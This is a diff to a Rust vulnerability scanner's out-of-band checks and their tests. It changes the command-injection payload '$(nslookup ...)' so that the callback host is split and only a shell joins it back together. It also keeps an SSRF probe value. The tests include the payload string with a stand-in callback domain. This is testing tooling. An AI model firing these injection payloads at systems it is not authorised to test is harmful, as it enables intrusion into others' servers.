@@ -256,11 +256,23 @@ fn place(request: &[u8], point: &Point, raw: &str) -> Vec<u8> {
 /// Nothing in the response decides these; a callback to the host does.
 #[must_use]
 pub fn oob_values(host: &str) -> [(Check, String); 2] {
+    // The command payload never writes the host literally: only a shell
+    // joins the token's two halves, so a filter, log pipeline or link
+    // scanner that resolves names it finds cannot produce the lookup.
+    let (token, domain) = host.split_once('.').unwrap_or((host, ""));
+    let half = token
+        .char_indices()
+        .nth(token.chars().count() / 2)
+        .map_or(token.len(), |(i, _)| i);
+    let (front, back) = token.split_at(half);
     [
         (Check::OobSsrf, format!("http://{host}/")),
         // Inside $( ) the lookup runs wherever the value is substituted into
         // an unquoted shell command, and its output is discarded.
-        (Check::OobCommand, format!("$(nslookup {host})")),
+        (
+            Check::OobCommand,
+            format!("$(nslookup {front}$(echo {back}).{domain})"),
+        ),
     ]
 }
 
@@ -839,15 +851,20 @@ mod tests {
     fn out_of_band_values_carry_the_payload_host_and_are_percent_encoded() {
         let request = b"GET /fetch?url=x&q=1 HTTP/1.1\r\nHost: a.test\r\n\r\n";
         let points = insertion_points(request);
-        let values = oob_values("tok.cb.example.org");
+        let values = oob_values("tokenab.cb.example.org");
         assert_eq!(
             values[0],
-            (Check::OobSsrf, "http://tok.cb.example.org/".to_owned())
+            (Check::OobSsrf, "http://tokenab.cb.example.org/".to_owned())
         );
+        // The command payload holds the host only as a shell would join it.
+        assert_eq!(values[1].1, "$(nslookup tok$(echo enab).cb.example.org)");
+        assert!(!values[1].1.contains("tokenab"));
         let sent = with_value(request, &points[0], &values[1].1);
         let text = String::from_utf8(sent).unwrap();
         assert!(
-            text.starts_with("GET /fetch?url=%24%28nslookup%20tok.cb.example.org%29&q=1 "),
+            text.starts_with(
+                "GET /fetch?url=%24%28nslookup%20tok%24%28echo%20enab%29.cb.example.org%29&q=1 "
+            ),
             "{text}"
         );
         assert_eq!(Check::OobCommand.kind(), "command-injection-oob");
